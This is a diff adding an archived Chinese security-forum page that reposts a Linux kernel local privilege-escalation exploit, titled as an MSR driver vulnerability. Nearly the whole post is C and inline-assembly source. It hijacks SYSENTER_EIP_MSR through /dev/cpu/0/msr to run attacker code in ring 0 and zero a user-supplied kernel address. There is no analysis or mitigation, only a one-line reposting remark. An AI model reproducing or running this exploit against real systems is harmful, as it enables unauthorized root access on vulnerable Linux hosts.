@@ -1,0 +1,283 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Linux内核MSR驱动程序权限提升漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Linux内核MSR驱动程序权限提升漏洞</h1>
+
+<div class="meta">
+
+作者：xiaowei
+
+<br>
+
+发布时间：2013-08-09 10:44:31
+
+<br>
+
+浏览：4233
+
+&nbsp;&nbsp;
+
+评论：11
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Linux内核MSR驱动程序权限提升漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-08-09 10:44:31</span>
+<span class="meta_comments"><a href="articles-23835.html#comments">11</a></span>
+                        <span class="meta_author"><a href="members-profile-6116.html" title="xiaowei" rel="author" class="article-meta-data"><i class="fa fa-user"></i>xiaowei</a></span>
+                        <span class="meta_eyes">4233</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">#define _GNU_SOURCE<br>
+#include &lt;stdio.h&gt;<br>
+#include &lt;sched.h&gt;<br>
+#include &lt;unistd.h&gt;<br>
+#include &lt;sys/types.h&gt;<br>
+#include &lt;sys/stat.h&gt;<br>
+#include &lt;fcntl.h&gt;<br>
+#include &lt;stdlib.h&gt;<br>
+#include &lt;sys/time.h&gt;<br>
+#include &lt;sys/resource.h&gt;<br>
+#include &lt;sys/mman.h&gt;<br>
+&nbsp;&nbsp;<br>
+#define SYSENTER_EIP_MSR 0x176<br>
+&nbsp;&nbsp;<br>
+u_int64_t msr;<br>
+&nbsp;&nbsp;<br>
+unsigned long ourstack[65536];<br>
+&nbsp;&nbsp;<br>
+u_int64_t payload_data[16];<br>
+&nbsp;&nbsp;<br>
+extern void *_ring0;<br>
+extern void *_ring0_end;<br>
+&nbsp;&nbsp;<br>
+void ring0(void)<br>
+{<br>
+__asm volatile(".globl _ring0\n"<br>
+&nbsp; &nbsp; "_ring0:\n"<br>
+&nbsp; &nbsp; ".intel_syntax noprefix\n"<br>
+&nbsp; &nbsp; ".code64\n"<br>
+&nbsp; &nbsp; // set up stack pointer with 'ourstack'<br>
+&nbsp; &nbsp; "mov esp, ecx\n"<br>
+&nbsp; &nbsp; // save registers, contains the original MSR value<br>
+&nbsp; &nbsp; "push rax\n"<br>
+&nbsp; &nbsp; "push rbx\n"<br>
+&nbsp; &nbsp; "push rcx\n"<br>
+&nbsp; &nbsp; "push rdx\n"<br>
+&nbsp; &nbsp; // play with the kernel here with interrupts disabled!<br>
+&nbsp; &nbsp; "mov rcx, qword ptr [rbx+8]\n"<br>
+&nbsp; &nbsp; "test rcx, rcx\n"<br>
+&nbsp; &nbsp; "jz skip_write\n"<br>
+&nbsp; &nbsp; "mov dword ptr [rcx], 0\n"<br>
+&nbsp; &nbsp; "skip_write:\n"<br>
+&nbsp; &nbsp; // restore MSR value before returning<br>
+&nbsp; &nbsp; "mov ecx, 0x176\n" // SYSENTER_EIP_MSR<br>
+&nbsp; &nbsp; "mov eax, dword ptr [rbx]\n"<br>
+&nbsp; &nbsp; "mov edx, dword ptr [rbx+4]\n"<br>
+&nbsp; &nbsp; "wrmsr\n"<br>
+&nbsp; &nbsp; "pop rdx\n"<br>
+&nbsp; &nbsp; "pop rcx\n"<br>
+&nbsp; &nbsp; "pop rbx\n"<br>
+&nbsp; &nbsp; "pop rax\n"<br>
+&nbsp; &nbsp; "sti\n"<br>
+&nbsp; &nbsp; "sysexit\n"<br>
+&nbsp; &nbsp; ".code32\n"<br>
+&nbsp; &nbsp; ".att_syntax prefix\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;".global _ring0_end\n"<br>
+&nbsp; &nbsp; "_ring0_end:\n"<br>
+&nbsp; &nbsp; );<br>
+}<br>
+&nbsp;&nbsp;<br>
+unsigned long saved_stack;<br>
+&nbsp;&nbsp;<br>
+int main(int argc, char *argv[])<br>
+{<br>
+&nbsp; &nbsp; cpu_set_t set;<br>
+&nbsp; &nbsp; int msr_fd;<br>
+&nbsp; &nbsp; int ret;<br>
+&nbsp; &nbsp; u_int64_t new_msr;<br>
+&nbsp; &nbsp; struct sched_param sched;<br>
+&nbsp; &nbsp; u_int64_t resolved_addr = 0ULL;<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; if (argc == 2)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;resolved_addr = strtoull(argv[1], NULL, 16);<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; /* can do this without privilege */<br>
+&nbsp; &nbsp; mlock(_ring0, (unsigned long)_ring0_end - (unsigned long)_ring0);<br>
+&nbsp; &nbsp; mlock(&amp;payload_data, sizeof(payload_data));<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; CPU_ZERO(&amp;set);<br>
+&nbsp; &nbsp; CPU_SET(0, &amp;set);<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; sched.sched_priority = 99;<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; ret = sched_setscheduler(0, SCHED_FIFO, &amp;sched);<br>
+&nbsp; &nbsp; if (ret) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fprintf(stderr, "Unable to set priority.\n");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit(1);<br>
+&nbsp; &nbsp; }<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; ret = sched_setaffinity(0, sizeof(cpu_set_t), &amp;set);<br>
+&nbsp; &nbsp; if (ret) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fprintf(stderr, "Unable to set affinity.\n");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit(1);<br>
+&nbsp; &nbsp; }<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; msr_fd = open("/dev/cpu/0/msr", O_RDWR);<br>
+&nbsp; &nbsp; if (msr_fd &lt; 0) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;msr_fd = open("/dev/msr0", O_RDWR);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (msr_fd &lt; 0) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;fprintf(stderr, "Unable to open /dev/cpu/0/msr\n");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;exit(1);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; lseek(msr_fd, SYSENTER_EIP_MSR, SEEK_SET);<br>
+&nbsp; &nbsp; ret = read(msr_fd, &amp;msr, sizeof(msr));<br>
+&nbsp; &nbsp; if (ret != sizeof(msr)) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fprintf(stderr, "Unable to read /dev/cpu/0/msr\n");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit(1);<br>
+&nbsp; &nbsp; }<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; // stuff some addresses in a buffer whose address we<br>
+&nbsp; &nbsp; // pass to the "kernel" via register<br>
+&nbsp; &nbsp; payload_data[0] = msr;<br>
+&nbsp; &nbsp; payload_data[1] = resolved_addr;<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; printf("Old SYSENTER_EIP_MSR = %016llx\n", msr);<br>
+&nbsp; &nbsp; fflush(stdout);<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; lseek(msr_fd, SYSENTER_EIP_MSR, SEEK_SET);<br>
+&nbsp; &nbsp; new_msr = (u_int64_t)(unsigned long)&amp;_ring0;<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; printf("New SYSENTER_EIP_MSR = %016llx\n", new_msr);<br>
+&nbsp; &nbsp; fflush(stdout);<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; ret = write(msr_fd, &amp;new_msr, sizeof(new_msr));<br>
+&nbsp; &nbsp; if (ret != sizeof(new_msr)) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fprintf(stderr, "Unable to modify /dev/cpu/0/msr\n");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit(1);<br>
+&nbsp; &nbsp; }<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; __asm volatile(<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;".intel_syntax noprefix\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;".code32\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"mov saved_stack, esp\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"lea ecx, ourstack\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"lea edx, label2\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"lea ebx, payload_data\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"sysenter\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"label2:\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"mov esp, saved_stack\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;".att_syntax prefix\n"<br>
+&nbsp; &nbsp; );<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp; printf("Success.\n");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp; return 0;<br>
+}<br>
+<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;献给有用的人，文章转载。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Wireless-articles.html">手机无线</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/61/16_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6116.html"><span>xiaowei</span></a><span class="posts">29篇文章</span><span class="posts">563篇回复</span><span class="verify"><img src="/images/certification.png" alt="浙江省台州市路桥区峰江中学 学生" title="浙江省台州市路桥区峰江中学 学生"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/xiaowei2b" target="_blank"></a><li><a href="http://weibo.com/xiaowei2b" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/xiaowei2b" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
